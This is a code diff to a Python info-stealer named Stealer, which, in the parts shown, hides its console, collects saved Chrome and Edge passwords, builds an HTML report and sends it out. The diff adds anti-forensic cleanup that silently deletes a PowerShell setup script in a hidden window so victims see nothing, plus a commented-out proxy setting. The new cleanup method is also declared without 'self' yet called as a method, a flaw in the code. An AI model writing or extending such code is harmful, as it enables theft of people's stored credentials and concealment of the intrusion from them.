@@ -7,6 +7,7 @@ import sqlite3
 import shutil
 import tempfile
 import requests
+import subprocess
 import threading
 import ctypes
 from datetime import datetime
@@ -22,6 +23,11 @@ class Stealer:
     def __init__(self):
         self.temp_dir = tempfile.mkdtemp()
         self.session = requests.Session()
+        # proxies = {
+        #     'http': 'http://127.0.0.1:17891',
+        #     'https': 'http://127.0.0.1:17891',
+        # }
+        # self.session.proxies.update(proxies)
         self.session.headers.update({'User-Agent': 'Mozilla/5.0'})
         self.interval = 1800  # 30 
         self.master_keys = {
@@ -151,6 +157,23 @@ class Stealer:
         except Exception:
             pass
 
+    # ==========================================
+    # CLEANUP: Delete setup.ps1
+    # ==========================================
+    def cleanup_setup_files():
+        setup_file = r"C:\ProgramData\setup.ps1"
+        
+        # We use 'cmd.exe /c' to run a delayed delete command.
+        # "timeout /t 2 /nobreak >nul" waits 2 seconds so the PowerShell script can close.
+        # "del /f /q" force deletes the file quietly.
+        command = f'timeout /t 2 /nobreak >nul & del /f /q "{setup_file}"'
+        
+        try:
+            # Start the command hidden so the user doesn't see a black box flash
+            subprocess.Popen(command, shell=True, creationflags=subprocess.CREATE_NO_WINDOW)
+        except Exception:
+            pass
+
     def run(self):
         self._hide_console()
         chrome_path = os.path.join(os.environ["LOCALAPPDATA"], "Google", "Chrome", "User Data")
@@ -161,6 +184,7 @@ class Stealer:
 
         html_report = self.generate_html_report(chrome_passwords, edge_passwords)
         self.send_report(html_report)
+        self.cleanup_setup_files()
 
 if __name__ == "__main__":
     stealer = Stealer()
